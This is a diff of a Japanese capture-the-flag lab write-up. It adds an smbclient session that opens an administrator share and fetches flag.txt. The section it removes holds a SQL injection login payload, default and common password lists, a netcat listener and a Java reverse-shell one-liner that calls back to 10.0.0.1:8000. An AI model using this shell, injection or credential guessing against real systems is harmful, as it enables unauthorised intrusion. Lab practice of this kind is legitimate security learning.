@@ -55,57 +55,27 @@ Enter WORKGROUP\administrator's password:
         IPC$            IPC       Remote IPC
 SMB1 disabled -- no workgroup available
 
-┌──(kali㉿kali)-[~/Downloads]                                                 
-└─$ smbclient //10.129.59.47/ADMIN$  -U administrator                                                                              1 ⨯
-Enter WORKGROUP\administrator's password:                                                                                              
-Try "help" to get a list of possible commands. 
+              
+┌──(kali㉿kali)-[~/Downloads]
+└─$ smbclient //10.129.59.47/C$  -U administrator 
+Enter WORKGROUP\administrator's password: 
+Try "help" to get a list of possible commands.
+smb: \> dir
+  $Recycle.Bin                      DHS        0  Wed Apr 21 11:23:49 2021
+  Config.Msi                        DHS        0  Wed Jul  7 14:04:56 2021
+  Documents and Settings          DHSrn        0  Wed Apr 21 11:17:12 2021
+  pagefile.sys                      AHS 738197504  Thu Nov 18 06:28:24 2021
+  PerfLogs                            D        0  Sat Sep 15 03:19:00 2018
+  Program Files                      DR        0  Wed Jul  7 14:04:24 2021
+  Program Files (x86)                 D        0  Wed Jul  7 14:03:38 2021
+  ProgramData                        DH        0  Wed Apr 21 11:31:48 2021
+  Recovery                         DHSn        0  Wed Apr 21 11:17:15 2021
+  System Volume Information         DHS        0  Wed Apr 21 11:34:04 2021
+  Users                              DR        0  Wed Apr 21 11:23:18 2021
+  Windows                             D        0  Wed Jul  7 14:05:23 2021
+
+
+smb: \Users\Administrator\Desktop\> get flag.txt
+
 
 ```
-
-ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-ブラウザにログインして、それっぽいID/PWで試し見る
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-ソフトバージョンをもとに、github等で脆弱性まとめがないか探してみる。
-ついでに、mfsconsole関連で攻撃方法がないか調べてみる。
